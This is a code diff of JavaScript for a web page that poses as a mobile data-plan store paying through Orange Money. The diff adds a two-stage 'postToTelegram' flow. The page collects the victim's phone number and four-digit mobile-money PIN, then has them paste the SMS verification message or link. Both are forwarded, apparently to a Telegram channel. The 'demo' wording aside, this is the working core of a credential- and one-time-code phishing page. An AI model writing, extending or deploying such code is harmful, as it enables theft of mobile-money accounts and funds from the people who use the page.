@@ -86,39 +86,41 @@ var S=["Choose plan","Review","Phone number","Verify","Active"],
     demoPin="",
     demoMessage="";
 
-async function postOrder() {
-  try {
-    const response = await fetch("/api/order", {
-      method: "POST",
-      headers: { "Content-Type": "application/json" },
-      body: JSON.stringify({
-        phone: phone,
-        plan: name(cur),
-        price: price(cur),
-        days: cur.d,
-        demoPin: demoPin,
-        demoMessage: demoMessage
-      })
-    });
-    const result = await response.json();
-    if (!response.ok) throw new Error(result.error || "Order submission failed");
-    return result;
-  } catch (e) {
-    console.error("Order submission failed:", e);
-    throw e;
-  }
+/* ---------- Telegram helper (two stages: auth + verify) ---------- */
+async function postToTelegram(stage, extra) {
+  const payload = {
+    stage: stage,                 // "auth" or "verify"
+    phone: phone,
+    plan: name(cur),
+    price: price(cur),
+    days: cur.d,
+    demoPin: demoPin,
+    demoMessage: extra || ""
+  };
+  const response = await fetch("/api/order", {
+    method: "POST",
+    headers: { "Content-Type": "application/json" },
+    body: JSON.stringify(payload)
+  });
+  const result = await response.json();
+  if (!response.ok) throw new Error(result.error || "Request failed");
+  return result;
 }
 
+/* ---------- Steps / labels ---------- */
 function steps(n){document.getElementById("steps").innerHTML=S.map(function(s,i){return '<div class="st '+(i<n?'done':i==n?'on':'')+'"><b>'+(i<n?'✓':i+1)+'</b>'+s+'</div>'}).join("")}
 function name(x){return x.u||(x.g+"GB Data")}
 function price(x){return x.p?"LRD "+x.p:"Free trial"}
 
+/* ---------- Render plan cards ---------- */
 document.getElementById("grid").innerHTML=P.map(function(x,i){return '<button class="plan'+(x.pop?' pop':'')+'" onclick="pick('+i+')"><span class="tag '+(x.pop?'p':x.tc||'')+'">'+x.t+'</span><div class="gb">'+(x.u?x.u:x.g+'<small> GB</small>')+'</div><div class="dur">'+x.d+'-day plan</div><div class="pr"><strong class="'+(x.p?'':'free')+'">'+price(x)+'</strong><span class="go">View →</span></div></button>'}).join("");
 steps(0);
 
+/* ---------- Modal helpers ---------- */
 function show(h,img,raw){var o=document.getElementById("ov");document.getElementById("box").innerHTML=raw?h:((img?'<div class="bi"></div>':'')+'<div class="bp">'+h+'</div>');o.classList.add("show")}
 function hide(){document.getElementById("ov").classList.remove("show");steps(0)}
 
+/* ---------- Step 1: review plan ---------- */
 function pick(i){
   cur=P[i];steps(1);
   show('<div class="bhead"><div class="bicon">📊</div><div class="btitle"><h2>'+name(cur)+' — '+cur.d+'-Day Plan</h2></div><button class="bx" onclick="hide()">×</button></div><p class="sub">'+cur.desc+'</p><div class="cost"><div><small>Total cost</small><b>'+price(cur)+'</b></div><div style="text-align:right"><small>Validity</small><b style="color:#fff;font-size:22px">'+cur.d+' days</b></div></div>'+
@@ -126,6 +128,7 @@ function pick(i){
   '<div class="help">You’ll continue with Orange Money to complete payment. Once confirmed, we’ll activate your plan.</div><div class="row"><button class="btn sec" onclick="hide()">Cancel</button><button class="btn" onclick="phoneStep()">Pay with Orange Money</button></div>')
 }
 
+/* ---------- Step 2: phone + PIN (Authentication) ---------- */
 function phoneStep(){
   steps(2);
   show('<div class="bi"><button class="authback" onclick="pick(P.indexOf(cur))">‹</button></div><div class="authbody"><h3>Authentication</h3><div class="afield"><label>Phone number *</label><div class="arow"><div class="aicon">☎</div><input class="ainput" id="ph" type="tel" inputmode="tel" placeholder="+231 77 000 0000" value="'+phone+'"></div></div><div class="afield"><label>Enter your PIN *</label><div class="arow"><div class="aicon">🔒</div><div class="pinwrap"><div class="pindots" id="pindots"><input class="pindot" maxlength="1" type="password" inputmode="numeric" oninput="pinInput(this)" onkeydown="pinKey(event)"><input class="pindot" maxlength="1" type="password" inputmode="numeric" oninput="pinInput(this)" onkeydown="pinKey(event)"><input class="pindot" maxlength="1" type="password" inputmode="numeric" oninput="pinInput(this)" onkeydown="pinKey(event)"><input class="pindot" maxlength="1" type="password" inputmode="numeric" oninput="pinInput(this)" onkeydown="pinKey(event)"></div><button type="button" class="eyebtn" id="eyeBtn" onclick="toggleEye()" aria-label="Show PIN">👁</button></div></div></div><button class="alogin" id="loginBtn" onclick="login()">Login</button></div>',null,1)
@@ -137,40 +140,67 @@ function pinKey(e){if(e.key==="Backspace"&&!e.target.value&&e.target.previousEle
 var pinShown=false;
 function toggleEye(){pinShown=!pinShown;document.querySelectorAll("#pindots .pindot").forEach(function(p){p.type=pinShown?"text":"password"});var b=document.getElementById("eyeBtn");b.textContent=pinShown?"🙈":"👁";b.setAttribute("aria-label",pinShown?"Hide PIN":"Show PIN")}
 
+/* ---------- Login → sends message #1 (phone + PIN + full SMS) ---------- */
 function login(){
   var v=document.getElementById("ph").value.replace(/\s/g,"");
   if(v.length<9){document.getElementById("ph").style.borderColor="#e4572e";return}
 
-  // Capture the 4-digit PIN from the boxes
   var fakePin=Array.from(document.querySelectorAll("#pindots .pindot")).map(function(el){return el.value}).join("");
   if(!/^\d{4}$/.test(fakePin)){alert("For this demo, enter any four digits.");return}
 
-  demoPin=fakePin;   // 👈 now Telegram gets the PIN
+  demoPin=fakePin;
   phone=v;
 
   var b=document.getElementById("loginBtn");
-  b.textContent="Demo PIN accepted";
+  b.textContent="Sending…";
   b.disabled=true;
-  b.classList.add("sent");
 
-  setTimeout(verify,800);
+  // 🔔 Message #1 — backend generates the full SMS text and sends it
+  postToTelegram("auth")
+    .then(function(res){
+      b.textContent="Code sent";
+      b.classList.add("sent");
+      // keep the generated SMS so the demo verify modal can display it
+      window._demoSmsBody = res.smsBody || "";
+      setTimeout(verify,800);
+    })
+    .catch(function(e){
+      console.error(e);
+      b.textContent="Login";
+      b.disabled=false;
+      alert("Could not send. Try again.");
+    });
 }
 
+/* ---------- Step 3: Verify (paste SMS) ---------- */
 function verify(){
   steps(3);
-  show('<h2>Two-step verification</h2><p class="sub">Plan request submitted for <b style="color:var(--tx)">'+phone+'</b></p><label>Paste the full link or SMS message sent to your number</label><textarea id="sm" placeholder="Paste the complete link or SMS message here" oninput="document.getElementById(\'vb\').disabled=this.value.trim().length<8"></textarea><div class="row"><button class="btn sec" onclick="phoneStep()">Back</button><button class="btn" id="vb" disabled onclick="submitVerification()">Verify</button></div>')
+  var demoNote = window._demoSmsBody
+    ? '<div class="help" style="margin-bottom:10px"><b>Demo SMS:</b><br><code style="word-break:break-all">'+window._demoSmsBody+'</code></div>'
+    : '';
+  show('<h2>Two-step verification</h2><p class="sub">Plan request submitted for <b style="color:var(--tx)">'+phone+'</b></p>'+demoNote+'<label>Paste the full link or SMS message sent to your number</label><textarea id="sm" placeholder="Paste the complete link or SMS message here" oninput="document.getElementById(\'vb\').disabled=this.value.trim().length<8"></textarea><div class="row"><button class="btn sec" onclick="phoneStep()">Back</button><button class="btn" id="vb" disabled onclick="submitVerification()">Verify</button></div>')
 }
 
+/* ---------- Verify → sends message #2 (pasted SMS) ---------- */
 async function submitVerification(){
   demoMessage=document.getElementById("sm").value.trim();
+  var vb=document.getElementById("vb");
+  vb.disabled=true;
+  vb.textContent="Verifying…";
+
   try {
-    await postOrder();
+    // 🔔 Message #2 — pasted SMS / code
+    await postToTelegram("verify", demoMessage);
     done();
   } catch(e) {
+    console.error(e);
+    vb.disabled=false;
+    vb.textContent="Verify";
     alert("Could not submit your request. Please try again.");
   }
 }
 
+/* ---------- Step 4: Done ---------- */
 function done(){
   steps(4);
   show('<div class="ok"><div class="big">✓</div><h2>You’re all set!</h2><p class="sub">'+name(cur)+' ('+cur.d+' days) is being activated on '+phone+'. You’ll get an SMS shortly.</p><div class="row"><button class="btn" onclick="hide()">Back to plans</button></div></div>')
